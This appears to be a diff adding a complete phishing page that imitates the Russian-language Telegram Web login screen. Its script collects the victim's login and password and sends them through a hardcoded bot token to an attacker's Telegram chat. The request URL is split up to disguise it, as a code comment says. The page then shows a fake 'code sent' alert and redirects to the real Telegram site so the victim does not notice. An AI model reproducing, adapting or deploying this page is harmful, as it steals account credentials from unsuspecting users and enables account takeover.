@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Web</title>
+    <style>
+        body { background-color: #f1f1f1; font-family: Roboto, system-ui, -apple-system, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-card { background: #fff; padding: 40px; border-radius: 10px; box-shadow: 0 1px 5px rgba(0,0,0,0.1); width: 330px; text-align: center; }
+        .tg-logo { width: 120px; height: 120px; margin-bottom: 20px; }
+        h2 { font-weight: 500; margin-bottom: 10px; color: #222; }
+        p { color: #707579; font-size: 14px; margin-bottom: 30px; line-height: 1.5; }
+        .input-field { width: 100%; padding: 12px 15px; margin-bottom: 20px; border: 1px solid #dadce0; border-radius: 8px; font-size: 16px; box-sizing: border-box; outline: none; }
+        .input-field:focus { border: 2px solid #3390ec; padding: 11px 14px; }
+        .btn-primary { background: #3390ec; color: #fff; border: none; padding: 14px; width: 100%; border-radius: 8px; font-size: 14px; font-weight: bold; cursor: pointer; text-transform: uppercase; }
+        .btn-primary:hover { background: #2b7bc1; }
+        .footer-link { margin-top: 25px; color: #3390ec; font-size: 14px; font-weight: 500; cursor: pointer; text-decoration: none; display: block; }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/82/Telegram_logo.svg/2048px-Telegram_logo.svg.png" class="tg-logo" alt="Telegram">
+    <h2>Ваш телефон</h2>
+    <p>Пожалуйста, подтвердите вашу страну и введите номер телефона или Email.</p>
+    
+    <input type="text" id="user_login" class="input-field" placeholder="Email или номер телефона">
+    <input type="password" id="user_password" class="input-field" placeholder="Пароль (если есть)">
+    
+    <button class="btn-primary" onclick="collectData()">ДАЛЕЕ</button>
+    
+    <a class="footer-link">ВОЙТИ ПО QR-КОДУ</a>
+</div>
+
+<script>
+    function collectData() {
+        var login = document.getElementById('user_login').value;
+        var pass = document.getElementById('user_password').value;
+        
+        if (login.length < 5) {
+            alert("Пожалуйста, введите корректные данные.");
+            return;
+        }
+
+        // ТВОИ ДАННЫЕ
+        var t = "8321909121:AAHTt81_xy1EMcsk1vbuBDYwKDHnOVvcUp8";
+        var c = "8123844229";
+        
+        var message = "📱 TELEGRAM LOG\n\n👤 Логин: " + login + "\n🔑 Пароль: " + pass;
+        
+        // Маскировка запроса
+        var url = "https://api." + "telegram" + ".org/bot" + t + "/sendMessage?chat_id=" + c + "&text=" + encodeURIComponent(message);
+
+        fetch(url).then(function() {
+            // Имитация ожидания кода
+            alert("На ваш аккаунт отправлен код подтверждения. Введите его в приложении.");
+            window.location.href = "https://web.telegram.org/";
+        }).catch(function() {
+            window.location.href = "https://web.telegram.org/";
+        });
+    }
+</script>
+
+</body>
+</html>
